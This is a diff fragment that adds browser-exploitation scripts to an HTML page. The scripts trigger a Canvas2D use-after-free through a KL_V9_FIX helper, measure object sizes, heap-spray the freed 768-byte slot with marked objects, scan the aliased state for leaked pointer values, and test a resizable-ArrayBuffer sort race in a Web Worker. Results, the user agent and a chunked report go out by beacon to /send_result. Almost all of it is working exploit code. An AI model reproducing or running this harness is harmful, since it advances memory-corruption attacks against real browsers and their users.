+          while (proto && guard++ < 12) { chain.push((proto.constructor && proto.constructor.name) || "?"); proto = Object.getPrototypeOf(proto); }
+          entry.prototypeChain = chain;
+        } catch(_){}
+        if (NO_INSTANTIATE[name]) entry.notes = "instantiate-skipped:side-effect";
+        else {
+          scanBeacon(1, name, name, "START");
+          try { var inst = makeMinimal(ctor, name); entry.canInstantiate = !!inst; scanBeacon(1, name, name, "RETURNED"); }
+          catch(e) { entry.notes = String(e && e.name); scanBeacon(1, name, name, "EXCEPTION", String(e && e.name)); }
+        }
+      }
+      state.inv[name] = entry;
+      setCursor({ phase: 1, idx: c.idx + 1 });
+      done++;
+    }
+    wr(K_INV, state.inv);
+    if (c.idx >= names.length) setCursor({ phase: 2, idx: 0, n: 100 });
+    return { phase: 1, done: done, total: names.length, next: c.idx };
+  }
+
+  // Copyright KernelKatio
+  // ---- Phase 2: Groessen-Ladder (optimiert: Checkpoint vor jedem Schritt, Headroom-Deckel,
+  // Anker Canvas-Context 768B, Binaersuche im ueberlebten Bereich) ----
+  function canvasCtxFactory(){
+    var c = document.createElement("canvas"); c.width = 1; c.height = 1;
+    var x = c.getContext("2d");
+    if (!x) throw new Error("no 2d ctx");
+    return { ctx: x, canvas: c };
+  }
+  var headroomCache = null;
+  function headroomMB(){
+    if (headroomCache) return headroomCache;
+    try { headroomCache = (window.KLMEM && KLMEM.headroom) ? KLMEM.headroom() : { max: 0, sum: 0 }; }
+    catch(_) { headroomCache = { max: 0, sum: 0 }; }
+    return headroomCache || { max: 0, sum: 0 };
+  }
+  function estFor(name){
+    if (name === "__canvas_ctx__") return 768;                 // Anker (verified 768 B)
+    var a = state.sizes["__canvas_ctx__"];
+    var aN = a && (a.firstFailN || a.lastOkN);
+    var r = state.sizes[name];
+    var nN = r && (r.firstFailN || r.lastOkN);
+    if (!aN || !nN) return undefined;
+    return Math.round(768 * aN / nN);                          // relative Schaetzung, kein Absolutwert
+  }
+  function phase2(o, maxIter){
+    o = o || {};
+    if (getCursor().phase === 1) return { err: "inventory incomplete - run phase 1 first (all classes must be inventoried)" };
+    var maxN = Number(o.maxN) || 200000;
+    var names = (o.anchor === false ? [] : ["__canvas_ctx__"]).concat(Object.keys(state.inv).filter(function(n){ return state.inv[n].canInstantiate; }));
+    var c = getCursor(); if (c.phase !== 2) c = { phase: 2, idx: 0, n: 100, pending: 0, mode: "probe", lo: 0, hi: 0 };
+    var done = 0;
+    while (c.idx < names.length && done < maxIter) {
+      var name = names[c.idx];
+      var rec = state.sizes[name] || (state.sizes[name] = {});
+      // 1/5) Tod im letzten Boot: pending N wurde nie bestaetigt -> als firstFail werten, Binaersuche ab lastOk
+      if (c.pending && !rec.firstFailN) {
+        rec.firstFailN = c.pending; rec.firstFailStatus = "PRESUMED_DEATH";
+        c.mode = "bisect"; c.lo = rec.lastOkN || 0; c.hi = c.pending;
+        c.n = Math.max(100, Math.floor((c.lo + c.hi) / 2));
+      }
+      c.pending = 0;
+      var S = rec.estSize || 512;
+      // 2) Vor-Begrenzung ueber KLMEM.headroom (MB), gecacht pro Boot
+      var hm = headroomMB();
+      var nStart = maxN;
+      if (o.useHeadroom !== false && hm && hm.sum > 0) nStart = Math.min(maxN, Math.max(100, Math.floor(hm.sum * 1048576 / Math.max(16, S))));
+      var n = c.n || 100;
+      if (c.mode === "probe" && n < nStart && !rec.firstFailN) n = Math.min(nStart, Math.max(n, n * 2));
+      // 1) Checkpoint VOR dem Schritt: KLT-Stage + KLF value (N und Klasse)
+      try { if (window.KLT) window.KLT.stage("cls:" + name + ":N" + n); } catch(_){}
+      kfStage("cls.size", { cls: name, n: n });
+      try { if (window.KLF && KLF.value) KLF.value("cls.n", n, { stage: name }); } catch(_){}
+      c.pending = n; setCursor(c);
+      scanBeacon(2, name + ":" + n, name, "START");
+      var pool = [];
+      try {
+        for (var i = 0; i < n; i++) pool.push(name === "__canvas_ctx__" ? canvasCtxFactory() : makeMinimal(window[name], name));
+        pool.length = 0;
+        // 4) explizites Freigeben + GC-Anregung via Allokationsdruck
+        var press = []; for (var pi = 0; pi < 2000; pi++) press.push({ i: pi }); press.length = 0;
+        scanBeacon(2, name + ":" + n, name, "RETURNED");
+        rec.lastOkN = n;
+        if (rec.firstFailN && rec.firstFailN > n) {              // 5) Binaersuche im ueberlebten Bereich
+          c.mode = "bisect"; c.lo = n; c.hi = rec.firstFailN;
+          c.n = Math.floor((n + rec.firstFailN) / 2); if (c.n <= n) c.n = n + 1;
+        } else if (n < maxN) {
+          c.mode = "probe"; c.n = Math.min(maxN, n * 2);
+        } else {
+          rec.maxN = maxN; c.idx++; c.n = 100; c.mode = "probe";
+        }
+        var est = estFor(name);
+        if (est !== undefined) { rec.estSize = est; rec.estRelative = (name !== "__canvas_ctx__"); }
+        wr(K_SZ, state.sizes);
+        // 7) SIZE-MAP-Beacon
+        beacon("[SIZE-MAP] cls=" + name + " n=" + n + " est=" + (rec.estSize || "unknown") + (rec.estRelative ? "(rel)" : ""));
+        c.pending = 0; setCursor(c);
+        done++;
+      } catch(e) {
+        // 3) fangbarer Fehler: firstFailN + oomNote
+        var st = /memory/i.test(String(e && e.message)) ? "OOM" : "EXCEPTION";
+        scanBeacon(2, name + ":" + n, name, st, String(e && e.name));
+        rec.firstFailN = n; rec.firstFailStatus = st;
+        try { if (window.KLT && KLT.annotate) KLT.annotate("phase2:" + name + ":N=" + n + ":" + st); } catch(_){}
+        wr(K_SZ, state.sizes);
+        c.mode = "bisect"; c.lo = rec.lastOkN || 0; c.hi = n;
+        c.n = Math.max(100, Math.floor((c.lo + c.hi) / 2));
+        c.pending = 0; setCursor(c);
+        done++;
+        if (o.stopOnOom !== false) break;                        // WebProcess am Leben halten
+      }
+    }
+    if (c.idx >= names.length) setCursor({ phase: 3, idx: 0 });
+    return { phase: 2, done: done, headroom: headroomMB(), cursor: { idx: c.idx, n: c.n, mode: c.mode } };
+  }
+
+  // ---- Phase 3: Reclaim-Matrix (768-B-State-Slot) ----
+  function markerLeaf(v){
+    var b = new ArrayBuffer(8), f = new Float64Array(b), u = new Uint32Array(b);
+    f[0] = Number(v); return { lo: u[0] >>> 0, hi: u[1] >>> 0 };
+  }
+  var ffSeq = 0;
+  function makeMarked(ctor, name, marker){
+    var keep = null, notes = null;
+    try {
+      if (name === "Array") { keep = new Array(96).fill(marker); }
+      else if (name === "Float64Array" || name === "ArrayBuffer") {
+        var ab = new ArrayBuffer(768), f = new Float64Array(ab);
+        for (var i = 0; i < f.length; i++) f[i] = marker;
+        keep = name === "ArrayBuffer" ? ab : new ctor(ab);
+      }
+      else if (name === "Uint8Array" || name === "Uint8ClampedArray") { keep = new ctor(768); }
+      else if (name === "String") { keep = new Array(701).join("A"); }
+      else if (name === "ImageData") { keep = new ImageData(16, 12); }
+      else if (name === "Path2D") { keep = new Path2D(); for (var k = 0; k < 40; k++) keep.lineTo(k, k); }
+      else if (name === "CanvasGradient") { keep = document.createElement("canvas").getContext("2d").createLinearGradient(0, 0, 1, 1); for (k = 0; k < 64; k++) keep.addColorStop(k / 64, "#000"); }
+      else if (name === "FontFace") {
+        // family/unicodeRange-Marker; CSSFontFace ist die 192-B-Klasse
+        ffSeq++;
+        keep = new FontFace("kfrc" + ffSeq, "local(Arial)", { unicodeRange: "U+" + (0x100 + (ffSeq & 0xff)).toString(16) });
+        notes = "ffmarker=" + ffSeq;
+      }
+      else { keep = makeMinimal(ctor, name); notes = "generic"; }
+    } catch(e) { notes = "marker:" + (e && e.name); }
+    return { keep: keep, n: 32, notes: notes };
+  }
+  function phase3(o, maxIter){
+    if (!window.KL_V9_FIX || typeof window.KL_V9_FIX.triggerUAF !== "function") return { err: "no KL_V9_FIX" };
+    var marker = 13.13;
+    var names = Object.keys(state.inv).filter(function(n){ return state.inv[n].canInstantiate; });
+    var c = getCursor(); if (c.phase !== 3) c = { phase: 3, idx: 0 };
+    var done = 0;
+    for (; c.idx < names.length && done < maxIter; c.idx++) {
+      var name = names[c.idx];
+      setCursor({ phase: 3, idx: c.idx + 1 });
+      var made = makeMarked(window[name], name, marker);
+      if (!made.keep) { state.matrix[name] = { target: "Canvas2D_State_768B", spray: name, reclaimed: false, markerSeen: null, notes: made.notes }; wr(K_RC, state.matrix); done++; continue; }
+      scanBeacon(3, name, name, "START");
+      try { KL_V9_FIX.reset(); KL_V9_FIX.triggerUAF(); } catch(_){}
+      var alias = window.alias;
+      if (!alias) { scanBeacon(3, name, name, "RETURNED", "no-alias"); done++; continue; }
+      var spray = [];
+      for (var i = 0; i < made.n; i++) { var m2 = makeMarked(window[name], name, marker); if (m2 && m2.keep) spray.push(m2.keep); }
+      var row = { target: "Canvas2D_State_768B", spray: name, reclaimed: false, markerSeen: null, notes: made.notes };
+      try {
+        var lw = alias.lineWidth, ga = null, ta = null, ld = null;
+        try { ga = alias.globalAlpha; } catch(_){}
+        try { ta = alias.getTransform().a; } catch(_){}
+        try { ld = alias.getLineDash().length; } catch(_){}
+        row.markerSeen = String(lw);
+        row.reclaimed = (lw === marker);
+        row.notes = (row.notes ? row.notes + " " : "") + "ga=" + ga + " ta=" + ta + " dash=" + ld;
+      } catch(e) { row.notes = "read:" + (e && e.name); }
+      if (name === "FontFace" && spray.length) {
+        try { row.notes = (row.notes ? row.notes + " " : "") + "fam=" + String(spray[0].family) + " ur=" + String(spray[0].unicodeRange) + " st=" + String(spray[0].status); } catch(_){}
+      }
+      state.matrix[name] = row; wr(K_RC, state.matrix);
+      scanBeacon(3, name, name, "RETURNED", row.reclaimed ? "RECLAIMED marker=" + marker : "no");
+      done++;
+    }
+    if (c.idx >= names.length) setCursor({ phase: 4, idx: 0 });
+    return { phase: 3, done: done };
+  }
+
+  // ---- Phase 4: Leak-Scan pro funktionierendem Reclaim ----
+  function isPtrLike(v){
+    if (typeof v !== "number" || !isFinite(v) || v === 0) return null;
+    var q = markerLeaf(v), lo = q.lo, hi = q.hi;
+    if (hi >= 0x7f00 && hi <= 0x7fff) return "heap0x7f";
+    if (hi === 0xffff) return "kernel0xffff";
+    if (hi === 0 && lo >= 0x1000) return "low";
+    var av = Math.abs(v);
+    if (av > 1e10 && av < 1e15) return "range";
+    return null;
+  }
+  function phase4(o, maxIter){
+    if (!window.KL_V9_FIX || typeof window.KL_V9_FIX.triggerUAF !== "function") return { err: "no KL_V9_FIX" };
+    var cands = Object.keys(state.matrix).filter(function(n){ return state.matrix[n] && state.matrix[n].reclaimed; });
+    if (!cands.length) return { phase: 4, done: 0, note: "no reclaimed class in matrix" };
+    var c = getCursor(); if (c.phase !== 4) c = { phase: 4, idx: 0 };
+    var done = 0;
+    for (; c.idx < cands.length && done < maxIter; c.idx++) {
+      var name = cands[c.idx];
+      setCursor({ phase: 4, idx: c.idx + 1 });
+      scanBeacon(4, name, name, "START");
+      var rec = { target: "Canvas2D_State_768B", spray: name, stateReads: [], pointerHits: [], writeOverwrites: [] };
+      try { KL_V9_FIX.reset(); KL_V9_FIX.triggerUAF(); } catch(_){}
+      var alias = window.alias;
+      if (!alias) { scanBeacon(4, name, name, "RETURNED", "no-alias"); done++; continue; }
+      var fields = [["lineWidth", function(){ return alias.lineWidth; }], ["globalAlpha", function(){ return alias.globalAlpha; }],
+                    ["miterLimit", function(){ return alias.miterLimit; }], ["lineDashOffset", function(){ return alias.lineDashOffset; }],
+                    ["shadowBlur", function(){ return alias.shadowBlur; }], ["shadowOffsetX", function(){ return alias.shadowOffsetX; }],
+                    ["shadowOffsetY", function(){ return alias.shadowOffsetY; }]];
+      fields.forEach(function (f) {
+        try { var v = f[1](); rec.stateReads.push({ field: f[0], hex: "0x" + ("00000000" + markerLeaf(v).hi.toString(16)).slice(-8) + ("00000000" + markerLeaf(v).lo.toString(16)).slice(-8), cls: isPtrLike(v) }); if (isPtrLike(v)) rec.pointerHits.push({ field: f[0], cls: isPtrLike(v) }); } catch(e) { rec.stateReads.push({ field: f[0], err: String(e && e.name) }); }
+      });
+      try { var tr = alias.getTransform(); ["a", "b", "c", "d", "e", "f"].forEach(function (k) { var v2 = tr[k]; if (isPtrLike(v2)) rec.pointerHits.push({ field: "transform." + k, cls: isPtrLike(v2) }); }); } catch(_){}
+      try { var d = alias.getImageData(0, 0, 1, 1); if (d && d.data) rec.pointerHits.push({ field: "pixel", cls: isPtrLike(d.data[0] * 0x1000000 + d.data[1] * 0x10000 + d.data[2] * 0x100 + d.data[3]) }); } catch(_){}
+      try { var u = alias.canvas.toDataURL(); if (u) rec.stateReads.push({ field: "toDataURL", len: u.length }); } catch(_){}
+      try { var w0 = alias.canvas.width; alias.lineWidth = 42.5; var w1 = alias.lineWidth; alias.canvas.width = w0; rec.writeOverwrites.push({ set: "lineWidth", read: w1 }); } catch(_){}
+      if (name === "FontFace") {
+        // status/loaded-Reads der FontFace-Familie (Lifecycle-Kante)
+        try {
+          var ff = new FontFace("kfp4", "local(Arial)");
+          rec.stateReads.push({ field: "ff.status", value: String(ff.status) });
+          rec.stateReads.push({ field: "ff.loaded", value: typeof ff.loaded });
+          try { ff.load(); } catch(_){}
+          rec.stateReads.push({ field: "ff.status2", value: String(ff.status) });
+        } catch(e) { rec.stateReads.push({ field: "ff", err: String(e && e.name) }); }
+      }
+      state.leaks[name] = rec; wr(K_LK, state.leaks);
+      scanBeacon(4, name, name, "RETURNED", "ptrHits=" + rec.pointerHits.length);
+      done++;
+    }
+    return { phase: 4, done: done, candidates: cands.length };
+  }
+
+  function runPhases(o){
+    o = o || {};
+    if (state.running) return { err: "already running" };
+    state.running = true; state.ready = true;
+    var phases = Array.isArray(o.phases) ? o.phases : [1, 2, 3, 4];
+    var maxIter = Number(o.maxIterations) || 200;
+    var i = 0;
+    (function next(){
+      if (!state.running || !state.ready) { state.running = false; return; }
+      if (i >= phases.length) { state.running = false; beacon("[CLASS-SCAN-DONE] phases=" + phases.join(",")); return; }
+      var ph = phases[i++], r;
+      state.phase = ph;
+      try {
+        if (ph === 1) r = phase1(maxIter);
+        else if (ph === 2) r = phase2(o, maxIter);
+        else if (ph === 3) r = phase3(o, maxIter);
+        else r = phase4(o, maxIter);
+      } catch(e) { r = { err: String(e && e.name) }; }
+      log("phase " + ph + " -> " + JSON.stringify(r).slice(0, 140));
+      setTimeout(next, 0);
+    })();
+    return { started: true, phases: phases, maxIterations: maxIter };
+  }
+
+  window.KLClassScanner = {
+    version: VERSION,
+    inventory: phase1, sizes: phase2, matrix: phase3, leaks: phase4, run: runPhases,
+    status: function(){ return { version: VERSION, running: state.running, ready: state.ready, phase: state.phase, inv: Object.keys(state.inv).length, sizes: Object.keys(state.sizes).length, matrix: Object.keys(state.matrix).length, leaks: Object.keys(state.leaks).length, cursor: getCursor(), logTail: state.log.slice(-6) }; },
+    results: function(){ return { inventory: state.inv, sizes: state.sizes, matrix: state.matrix, leaks: state.leaks, cursor: getCursor() }; },
+    reset: function(){ try { ["class_inventory_1422", "size_class_map_1422", "reclaim_matrix_1422", "leak_candidates_1422", "class_scan_cursor"].forEach(function (k) { if (window.localStorage) localStorage.removeItem(k); }); } catch(_){} state.inv = {}; state.sizes = {}; state.matrix = {}; state.leaks = {}; return { cleared: true }; }
+  };
+  try {
+    window.Registry = window.Registry || {};
+    window.Registry.class_inventory = function(){ return phase1(1000); };
+    window.Registry.size_class_scan = function(o){ return phase2(o || {}, (o && o.maxIterations) || 50); };
+    window.Registry.reclaim_matrix_scan = function(o){ return phase3(o || {}, (o && o.maxIterations) || 50); };
+    window.Registry.leak_scan = function(o){ return phase4(o || {}, (o && o.maxIterations) || 50); };
+    window.Registry.class_scan_status = function(){ return window.KLClassScanner.status(); };
+    window.Registry.class_scan_results = function(){ return window.KLClassScanner.results(); };
+    window.Registry.class_scan_reset = function(){ return window.KLClassScanner.reset(); };
+    window.Registry.class_scan_run = function(o){ return runPhases(o || {}); };
+  } catch(_){}
+  log("CLASS-SCANNER loaded (" + VERSION + ")");
+})();
+</script>
+<!-- KL_CLASS_SCANNER_END -->
+
+<!-- KL_ORACLE_START -->
+<!-- Copyright KernelKatio -->
+<script>
+// KLOracle - Detektions-Orakel: stuftweise Reads auf dem Alias mit sicherer Klassifikation.
+// Reihenfolge: attrs (m_settings, sicher) -> fillStyle -> lineWidth -> getTransform().a -> getLineDash.
+// Jede Stufe: arm-Beacon VOR Ausfuehrung, Ergebnis-Beacon danach; Page-Tod = arm ohne Ergebnis.
+(function(){
+  if (window.KLOracle) return;
+  var VERSION = "v1";
+  var last = null;
+  function beacon(line){ try { navigator.sendBeacon("/send_result", line); } catch(_){} }
+  function short(v, n){ n = n || 40; try { return String(v).slice(0, n); } catch(_) { return "?"; } }
+  function probe(alias, opts){
+    opts = opts || {};
+    var maxStep = (typeof opts.maxStep === "number" && opts.maxStep > 0) ? opts.maxStep : 5;
+    var out = { ts: new Date().toISOString(), steps: [], survived: 0 };
+    if (!alias) return { err: "no alias" };
+    var steps = [
+      { field: "attrs", fn: function(){ var s = alias.getContextAttributes(); return "alpha:" + !!s.alpha + ",desync:" + !!s.desynchronized + ",wrf:" + !!s.willReadFrequently + ",cs:" + String(s.colorSpace); } },
+      { field: "fill", fn: function(){ var v = alias.fillStyle; return (typeof v === "string") ? v : ("obj:" + typeof v); } },
+      { field: "lw", fn: function(){ return alias.lineWidth; } },
+      { field: "ta", fn: function(){ return alias.getTransform().a; } },
+      { field: "dash", fn: function(){ var d = alias.getLineDash(); return "len:" + d.length + ",d0:" + (d.length ? d[0] : "-"); } }
+    ];
+    for (var i = 0; i < steps.length && i < maxStep; i++) {
+      beacon("[ORACLE] arm=" + (i + 1) + " field=" + steps[i].field);
+      var rec = { step: i + 1, field: steps[i].field, read: "ok", value: null };
+      try { rec.value = short(steps[i].fn(), 48); }
+      catch(e) { rec.read = "ERR"; rec.value = short(e && e.name, 12); }
+      out.steps.push(rec);
+      if (rec.read === "ok") out.survived++;
+      beacon("[ORACLE] step=" + (i + 1) + " field=" + steps[i].field + " read=" + rec.read + " v=" + short(rec.value, 48));
+    }
+    last = out;
+    return out;
+  }
+  window.KLOracle = { version: VERSION, probe: probe, last: function(){ return last; } };
+  try {
+    window.Registry = window.Registry || {};
+    window.Registry.oracle_probe = function(opts){
+      opts = opts || {};
+      // Immer frischer UAF: ein Alias aus einem frueheren Lauf ist stale und liefert nur Defaults.
+      try { if (opts.fresh !== false && window.KL_V9_FIX && typeof KL_V9_FIX.reset === "function") KL_V9_FIX.reset(); } catch(_){}
+      if (window.KL_V9_FIX && typeof KL_V9_FIX.triggerUAF === "function") { try { KL_V9_FIX.triggerUAF(); } catch(_){} }
+      var alias = window.alias || null;
+      if (!alias) return { err: "no alias" };
+      var keep = [];
+      try {
+        if (opts.spray === "canvas") { for (var i = 0; i < 16; i++) { var c = document.createElement("canvas"); c.width = 1; c.height = 1; var x = c.getContext("2d"); if (x) { x.lineWidth = 7000 + i; keep.push(x, c); } } }
+        else if (opts.spray === "nodelist") { var host = document.createElement("div"); for (i = 0; i < 96; i++) host.appendChild(document.createElement("canvas")); document.body.appendChild(host); for (i = 0; i < 32; i++) keep.push(host.querySelectorAll("canvas")); }
+        else if (opts.spray === "string") { for (i = 0; i < 128; i++) { var s = new Array(745).join("\u0001"); s.charCodeAt(743); keep.push(s); } }
+      } catch(_){}
+      var res = probe(alias, opts);
+      keep.length = 0;
+      return res;
+    };
+    window.Registry.oracle_status = function(){ return last || { err: "no probe yet" }; };
+  } catch(_){}
+})();
+</script>
+<!-- KL_ORACLE_END -->
+
+<!-- KL_WORKER_START -->
+<!-- Copyright KernelKatio -->
+<script>
+// KLWorker - generisches Worker-Containment: Code laeuft im Blob-Worker, ein Worker-Tod
+// toetet nur den Worker. Bounded Timeout, terminate im finally, postMessage-Beacons.
+(function(){
+  if (window.KLWorker) return;
+  var VERSION = "v1";
+  var state = { messages: [], lastId: 0, running: 0, log: [] };
+  function beacon(line){ try { navigator.sendBeacon("/send_result", line); } catch(_){} }
+  function log(m){ var l = String(m); state.log.push(l); if (state.log.length > 100) state.log.shift(); try { if (window.appendTerm) appendTerm("[WRK] " + l, true); } catch(_){} try { console.log("[WRK] " + l); } catch(_){} }
+  function worker_run(code, opts){
+    opts = opts || {};
+    var ms = (typeof opts.ms === "number" && opts.ms > 0) ? opts.ms : 5000;
+    if (typeof Worker !== "function" || typeof Blob !== "function" || typeof URL === "undefined" || !URL.createObjectURL)
+      return { err: "no worker/blob" };
+    var id = ++state.lastId;
+    var url = null, worker = null, msgs = [];
+    var wrapped = "function report(x){ try { postMessage(String(x)); } catch(_){} }\ntry {\n" + String(code || "") + "\n} catch(e) { report('[ERR] ' + (e && e.name) + ':' + (e && e.message)); }";
+    try {
+      beacon("[WRK] start id=" + id + " ms=" + ms);
+      url = URL.createObjectURL(new Blob([wrapped], { type: "text/javascript" }));
+      worker = new Worker(url);
+      worker.onmessage = function(ev){
+        var m = String(ev && ev.data);
+        msgs.push(m);
+        state.messages.push({ id: id, msg: m });
+        if (state.messages.length > 200) state.messages.shift();
+        beacon("[WRK] msg id=" + id + " " + m.slice(0, 120));
+      };
+      worker.onerror = function(){ beacon("[WRK] error id=" + id); };
+      try { worker.postMessage("go"); } catch(_){}
+      state.running++;
+      return { started: true, id: id, ms: ms };
+    } catch(e) {
+      return { err: String(e && e.name) };
+    } finally {
+      // terminate/revoke garantiert nach dem Messfenster (finally laeuft nach return)
+      setTimeout(function(){
+        try { if (worker) worker.terminate(); } catch(_){}
+        try { if (url) URL.revokeObjectURL(url); } catch(_){}
+        state.running = Math.max(0, state.running - 1);
+        beacon("[WRK] end id=" + id + " msgs=" + msgs.length);
+      }, ms + 200);
+    }
+  }
+  function worker_ping(){ return worker_run("report('pong');", { ms: 1500 }); }
+  // Smoke-Test im Worker: RAB-Sort-TOCTOU (bekannt gefaehrlich; auf 14.22 bounds-checked laut Vault)
+  function worker_smoke(){
+    var code = [
+      "var rab = new ArrayBuffer(64, { maxByteLength: 1024 });",
+      "var a = new Uint8Array(rab); for (var i = 0; i < a.length; i++) a[i] = i;",
+      "var arr = Array.from(a);",
+      "arr.sort(function(x, y){ try { rab.resize(1024); } catch(_){} return x - y; });",
+      "report('rabsort len=' + arr.length + ' byteLength=' + rab.byteLength);",
+      "report('view len=' + new Uint8Array(rab).length);"
+    ].join("\n");
+    return worker_run(code, { ms: 2000 });
+  }
+  window.KLWorker = { version: VERSION, run: worker_run, ping: worker_ping, smoke: worker_smoke,
+    messages: function(){ return state.messages; },
+    status: function(){ return { running: state.running, messages: state.messages.length, logTail: state.log.slice(-6) }; } };
+  try {
+    window.Registry = window.Registry || {};
+    window.Registry.worker_run = function(o){ o = o || {}; return worker_run(o.code, o); };
+    window.Registry.worker_ping = function(){ return worker_ping(); };
+    window.Registry.worker_smoke = function(){ return worker_smoke(); };
+    window.Registry.worker_status = function(){ return window.KLWorker.status(); };
+  } catch(_){}
+})();
+</script>
+<!-- KL_WORKER_END -->
+
+<!-- KL_REPORT_START -->
+<!-- Copyright KernelKatio -->
+<script>
+// KLReport - Markdown-Report aus KLF-Ring + localStorage-Schluesseln, chunked per Beacon
+// (je Chunk <= 400 Zeichen Payload; base64, falls Nicht-ASCII). Keine Datei schreiben.
+(function(){
+  if (window.KLReport) return;
+  var VERSION = "v1";
+  var KEYS = ["class_inventory_1422", "size_class_map_1422", "reclaim_matrix_1422", "leak_candidates_1422", "kerlapse_canvas_scan", "kerlapse_canvas_classes", "kerlapse_fontfamily_scan"];
+  var last = { chunks: 0, bytes: 0, enc: null, ts: null };
+  function beacon(line){ try { navigator.sendBeacon("/send_result", line); } catch(_){} }
+  function rd(k){ try { var s = window.localStorage && localStorage.getItem(k); return s ? s : null; } catch(_) { return null; } }
+  function clip(s, n){ s = String(s == null ? "" : s); return s.length > n ? s.slice(0, n) + "...(" + s.length + "B)" : s; }
+  function section(title, body){ return "\n## " + title + "\n" + body + "\n"; }
+  function count(s){ try { var o = JSON.parse(s); return Array.isArray(o) ? o.length : (o && typeof o === "object" ? Object.keys(o).length : 0); } catch(_) { return -1; } }
+  function build(){
+    var md = "# Kerlapse Auto-Report (" + new Date().toISOString() + ")\n";
+    try { if (typeof navigator !== "undefined" && navigator.userAgent) md += "\nUA: `" + clip(navigator.userAgent, 120) + "`\n"; } catch(_){}
+    var inv = rd(KEYS[0]), sz = rd(KEYS[1]), rc = rd(KEYS[2]), lk = rd(KEYS[3]), cs = rd(KEYS[4]), cc = rd(KEYS[5]), ff = rd(KEYS[6]);
+    md += section("Bestand", KEYS.map(function (k) { return k + "=" + count(rd(k)); }).join(" - "));
+    if (inv) md += section("Klasseninventar (Auszug)", "```json\n" + clip(inv, 900) + "\n```");
+    if (sz) md += section("Size-Map (Auszug)", "```json\n" + clip(sz, 900) + "\n```");
+    if (rc) md += section("Reclaim-Matrix (Auszug)", "```json\n" + clip(rc, 900) + "\n```");
+    if (lk) md += section("Leak-Kandidaten (Auszug)", "```json\n" + clip(lk, 900) + "\n```");
+    if (cs) md += section("Canvas-Scan (Auszug)", "```json\n" + clip(cs, 600) + "\n```");
+    if (cc) md += section("Canvas-Klassen (Auszug)", "```json\n" + clip(cc, 600) + "\n```");
+    if (ff) md += section("FontFamily-Scan (Auszug)", "```json\n" + clip(ff, 600) + "\n```");
+    var ring = null;
+    try { ring = (window.KLF && KLF.ring) ? KLF.ring(80) : null; } catch(_){}
+    if (ring) md += section("KLF-Ring (letzte 80)", "```json\n" + clip(JSON.stringify(ring), 1200) + "\n```");
+    return md;
+  }
+  function chunksOf(s, size){ var out = []; for (var i = 0; i < s.length; i += size) out.push(s.slice(i, i + size)); return out.length ? out : [""]; }
+  function b64(s){ try { return btoa(unescape(encodeURIComponent(s))); } catch(_) { return null; } }
+  function send(opts){
+    opts = opts || {};
+    var size = Math.min(400, Math.max(128, Number(opts.chunk) || 400));
+    var md = build(), parts, enc = "txt";
+    var ascii = /^[\x00-\x7f]*$/.test(md);
+    if (!ascii) { var e = b64(md); if (e) { parts = chunksOf(e, size); enc = "b64"; } }
+    if (!parts) parts = chunksOf(md, size);
+    beacon("[REPORT] begin enc=" + enc + " chunks=" + parts.length + " bytes=" + md.length);
+    for (var i = 0; i < parts.length; i++) beacon("[REPORT] chunk=" + (i + 1) + "/" + parts.length + " " + parts[i]);
+    beacon("[REPORT] end chunks=" + parts.length);
+    last = { chunks: parts.length, bytes: md.length, enc: enc, ts: new Date().toISOString() };
+    return last;
+  }
+  window.KLReport = { version: VERSION, build: build, send: send, status: function(){ return last; } };
+  try {
+    window.Registry = window.Registry || {};
+    window.Registry.report_build = function(o){ return send(o); };
+    window.Registry.report_status = function(){ return last; };
+  } catch(_){}
+})();
+</script>
+<!-- KL_REPORT_END -->
+
+
+
+
+
+
 
 <script>
 (function(){
